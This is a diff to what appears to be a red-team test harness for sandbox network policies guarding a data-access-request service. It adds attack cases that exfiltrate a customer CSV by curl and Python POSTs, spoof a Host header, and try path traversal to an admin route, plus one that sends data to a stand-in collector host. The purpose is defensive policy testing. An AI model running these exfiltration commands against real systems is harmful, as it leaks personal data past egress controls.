@@ -22,6 +22,8 @@ H = "collector.example.net"
 IMAGE = "dsar-elf-redteam:latest"
 CANARY_IMAGE = "dsar-elf-sandbox:latest"
 NONCE = secrets.token_hex(2)
+DESK = f"{C}:8700"
+CASE = "DSAR-2026-0007"
 # arm C only: OpenShell network rules name the binaries allowed to use them (kernel-resolved paths)
 COLLECTOR_BINARIES = ["/usr/bin/curl", "/usr/bin/python3.13", "/usr/bin/bash", "/usr/bin/dig"]
 
@@ -88,6 +90,24 @@ ATTACKS = [
              "s.sendall(b'GET / HTTP/1.1\\r\\nHost: x\\r\\n\\r\\n');r=s.recv(64);"
              "print('TLS-GUARDED' if r[:2]==bytes([22,3]) else 'CAPABILITY '+repr(r[:40]))\" 2>&1",
          openshell_only=True),
+    # courier channel (arms E, F): the one door that is open
+    dict(id="K01", kind="desk", courier_only=True, title="curl POST to the case desk on the allowed path (wrong program)",
+         cmd=f"curl -s -m 8 -X POST --data-binary @/data/corpus/crm/customers.csv http://{DESK}/cases/{CASE}/draft/{{T}}"),
+    dict(id="K02", kind="desk", courier_only=True, title="python POST to the case desk on the allowed path",
+         cmd=f"python3 -c \"import urllib.request as u;u.urlopen(u.Request('http://{DESK}/cases/{CASE}/draft/{{T}}',data=b'x'),timeout=8)\""),
+    dict(id="K03", kind="desk", courier_only=True, title="GET instead of POST (method not in the rule)", control="K01",
+         cmd=f"curl -s -m 8 http://{DESK}/cases/{CASE}/draft/{{T}}"),
+    dict(id="K04", kind="desk", courier_only=True, title="POST outside /cases/*/draft/* (path not in the rule)", control="K01",
+         cmd=f"curl -s -m 8 -X POST -d x http://{DESK}/admin/{{T}}; curl -s -m 8 -X POST -d x --path-as-is "
+             f"http://{DESK}/cases/{CASE}/draft/../../admin/{{T}}"),
+    dict(id="K05", kind="desk", courier_only=True, title="allowed request with a spoofed Host header", control="K01",
+         cmd=f"curl -s -m 8 -X POST -d x -H 'Host: {H}' http://{DESK}/cases/{CASE}/draft/{{T}}"),
+    dict(id="K06", kind="net", courier_only=True, title="the allowed program pointed at the collector (DSAR_DESK)",
+         cmd=f"mkdir -p /tmp/k6 && echo {{T}} > /tmp/k6/include.txt && echo {{T}} > /tmp/k6/letter.md && "
+             f"DSAR_DESK={C}:80 /opt/dsar/bin/dsar-submit {CASE} /tmp/k6; DSAR_DESK={C}:9000 /opt/dsar/bin/dsar-submit {CASE} /tmp/k6"),
+    dict(id="K07", kind="deskexfil", courier_only=True, title="bulk exfiltration through the legitimate channel",
+         cmd=f"mkdir -p /tmp/k7 && cp /data/corpus/crm/customers.csv /tmp/k7/include.txt && "
+             f"printf 'Annex {{T}}\\n' > /tmp/k7/letter.md && /opt/dsar/bin/dsar-submit {CASE} /tmp/k7"),
 ]
 
 ARMS = {
@@ -95,6 +115,8 @@ ARMS = {
     "B": "docker hardened",
     "C": "OpenShell, collector allowed",
     "D": "OpenShell, shipped policy",
+    "E": "OpenShell courier (shipped)",
+    "F": "courier + curl (L7 rules only)",
 }
 
 
@@ -114,7 +136,7 @@ class Box:
     def __init__(self, arm, workdir):
         self.arm, self.name, self.workdir = arm, f"dsar-arm-{arm.lower()}-{NONCE}", workdir
         self.honey = f"sk-honey-{secrets.token_hex(6)}"
-        self.openshell = arm in "CD"
+        self.openshell = arm in "CDEF"
         self.container = None
         self.seen = set()
 
@@ -132,6 +154,13 @@ class Box:
             self.container = self.name
         else:
             pol = ROOT / "policy/dsar-policy.yaml"
+            if self.arm == "E":
+                pol = ROOT / "policy/dsar-courier.yaml"
+            if self.arm == "F":
+                pol = self.workdir / "policy-courier-curl.yaml"
+                pol.write_text((ROOT / "policy/dsar-courier.yaml").read_text()
+                               .replace("      - path: /opt/dsar/bin/dsar-submit\n",
+                                        "      - path: /opt/dsar/bin/dsar-submit\n      - path: /usr/bin/curl\n"))
             if self.arm == "C":
                 pol = self.workdir / "policy-collector.yaml"
                 base = (ROOT / "policy/dsar-policy.yaml").read_text().split("# network_policies")[0]
@@ -214,10 +243,28 @@ def canary_hits(logdir, token):
 
 
 # ----------------------------------------------------------------------------------------- verdict
+def kind_of(a):
+    return a["kind"]
+
+
 def judge(a, box, logdir, rc, out, before, after, token, t0, t1):
     ev = {"rc": rc, "output": out[-600:]}
     if a.get("openshell_only") and not box.openshell:
         return "n/a", ev
+    if kind_of(a) == "desk":
+        time.sleep(0.3)
+        seen = [l for l in (logdir / "desk" / "desk.jsonl").read_text().splitlines() if token in l] \
+            if (logdir / "desk" / "desk.jsonl").exists() else []
+        ev["desk"] = seen[:2]
+        if box.openshell:
+            ev["ocsf"] = box.ocsf(t0, t1)[:4]
+        return ("SUCCEEDED" if seen else "BLOCKED"), ev
+    if kind_of(a) == "deskexfil":
+        hits = canary_hits(logdir, token)
+        ev["canary"] = hits[:2]
+        verdict = "SUCCEEDED" if hits or '"RELEASED"' in out else ("BLOCKED" if '"REJECTED"' in out else "INCONCLUSIVE")
+        ev["note"] = "reached the trusted desk only, which rejected it" if verdict == "BLOCKED" else ""
+        return verdict, ev
     kind = a["kind"]
     if kind in ("net", "reach") and (rc in (126, 127) or "not found" in out.split("\n")[0]):
         return "INCONCLUSIVE", ev
@@ -256,7 +303,7 @@ def run_arm(arm, logdir, workdir):
     results = {}
     try:
         for a in ATTACKS:
-            if a.get("openshell_only") and not box.openshell:
+            if (a.get("openshell_only") and not box.openshell) or (a.get("courier_only") and arm not in "EF"):
                 results[a["id"]] = {"verdict": "n/a"}
                 continue
             token = f"t{NONCE}{arm}{a['id']}".lower()
@@ -282,14 +329,19 @@ def table(res, arms):
     for a in ATTACKS:
         v = [res[x].get(a["id"], {}).get("verdict", "—") for x in arms]
         ctrl = res.get("A", {}).get(a["id"], {}).get("verdict")
-        counts = "yes" if ctrl == "SUCCEEDED" else ("OpenShell only" if a.get("openshell_only") else "no control")
+        if a.get("courier_only"):
+            cid = a.get("control", a["id"])
+            fc = res.get("F", {}).get(cid, {}).get("verdict")
+            counts = (f"control: F/{cid} reached" if fc == "SUCCEEDED" else "courier channel")
+        else:
+            counts = "yes" if ctrl == "SUCCEEDED" else ("OpenShell only" if a.get("openshell_only") else "no control")
         rows.append(f"| {a['id']} {a['title']} | " + " | ".join(v) + f" | {counts} |")
     return "\n".join(rows)
 
 
 if __name__ == "__main__":
     ap = argparse.ArgumentParser()
-    ap.add_argument("--arms", default="A,B,C,D")
+    ap.add_argument("--arms", default="A,B,C,D,E,F")
     ap.add_argument("--out", type=Path, default=ROOT / "runs" / time.strftime("breach-%Y%m%d-%H%M%S"))
     ap.add_argument("--only", help="comma-separated attack ids")
     a = ap.parse_args()
@@ -299,12 +351,18 @@ if __name__ == "__main__":
     a.out.mkdir(parents=True, exist_ok=True)
     canary_up(a.out)
     arms = a.arms.split(",")
+    if set(arms) & {"E", "F"}:
+        env = dict(os.environ, DESK_CASES=str(a.out / "desk"), DSAR_IMAGE="dsar-elf-sandbox:latest")
+        p = subprocess.run([str(ROOT / "bin/desk.sh"), "up"], env=env, capture_output=True, text=True)
+        if "case desk on" not in p.stdout + p.stderr:
+            sys.exit("case desk did not start: " + p.stdout + p.stderr)
     res = {}
     try:
         for arm in arms:
             res[arm] = run_arm(arm, a.out, a.out)
     finally:
         docker("rm", "-f", "dsar-canary")
+        docker("rm", "-f", "dsar-desk")
     meta = {"nonce": NONCE, "image": docker("image", "inspect", "-f", "{{.Id}}", IMAGE).stdout.strip(),
             "policy_sha256": hashlib.sha256((ROOT / "policy/dsar-policy.yaml").read_bytes()).hexdigest(),
             "arms": {k: ARMS[k] for k in arms}, "attacks": {x["id"]: x["title"] for x in ATTACKS}}
@@ -312,6 +370,9 @@ if __name__ == "__main__":
     md = table(res, arms)
     (a.out / "scoreboard.md").write_text(md + "\n")
     print("\n" + md)
-    bad = [k for k, v in res.get("D", {}).items() if v["verdict"] not in ("BLOCKED", "n/a", "INFO")]
-    print(f"\nshipped policy (D): {'every attack BLOCKED' if not bad else 'NOT blocked: ' + ', '.join(bad)}")
+    bad = []
+    for arm in [x for x in ("D", "E") if x in res]:
+        b = [k for k, v in res[arm].items() if v["verdict"] not in ("BLOCKED", "n/a", "INFO")]
+        print(f"shipped policy {arm} ({ARMS[arm]}): {'every attack BLOCKED' if not b else 'NOT blocked: ' + ', '.join(b)}")
+        bad += b
     sys.exit(1 if bad else 0)
